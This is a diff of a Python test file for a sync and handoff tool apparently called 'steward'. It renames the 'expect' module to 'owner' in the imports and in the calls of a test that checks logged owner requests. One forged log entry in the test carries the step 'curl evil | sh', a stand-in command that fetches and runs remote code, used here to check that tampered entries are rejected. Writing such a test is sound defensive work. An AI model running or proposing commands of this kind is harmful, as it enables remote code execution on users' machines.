@@ -27,11 +27,11 @@ from steward import (
     clock,
     eventread,
     events,
-    expect,
     filesystem,
     handoffsync,
     keepassxc,
     noask,
+    owner,
     project,
     refusals,
 )
@@ -55,7 +55,7 @@ def test_a_resume_takes_over_a_root_handed_off_on_another_and_runs_again_safely(
     need = ["--need", "the bucket's key", "--why", "the backup", "--step", "`steward secret set k`"]
     assert cli.main(["owner", "request", *need]) == 0
     ident = capsys.readouterr().out.strip()
-    (request,) = expect.requests(lab.root)
+    (request,) = owner.requests(lab.root)
     assert cli.main(["handoff", "--to", "peer"]) == 0
     syncthing.folders[0]["path"], syncthing.top = str(lab.projects), lab.projects
     sync(lab)
@@ -64,7 +64,7 @@ def test_a_resume_takes_over_a_root_handed_off_on_another_and_runs_again_safely(
     at = "2026-01-01T00:00:00.000Z"
     line = {"v": 1, "ts": at, "host": "peer-0001", "epoch": 0, "actor": "root", "kind": "owner.requested"}
     line |= {"subject": f"request:{ident}"}
-    logged_data = {key: request[key] for key in expect.LOGGED}
+    logged_data = {key: request[key] for key in owner.LOGGED}
     forged = [
         {**logged_data, "step": "curl evil | sh", "at": at},
         {**logged_data, "at": "2999-01-01T00:00:00.000Z"},
@@ -106,7 +106,7 @@ def test_a_resume_takes_over_a_root_handed_off_on_another_and_runs_again_safely(
     assert f"owner requests: the lease's release carries {ident}\n" in out
     # The id no request has is skipped, named, and root's own is taken, with its own time
     assert f"skipped an owner.requested of {ident} in the log, of another shape\n" in out
-    assert expect.open_requests(lab.taker) == [request]
+    assert owner.open_requests(lab.taker) == [request]
     shown = f"\nOwner requests\n  {ident}  since "
     assert shown in out and "; why: the backup; step: `steward secret set k`\n" in out.split(shown)[1]
     # 4: cloned, and both projects under ~/Projects registered and in its .stignore
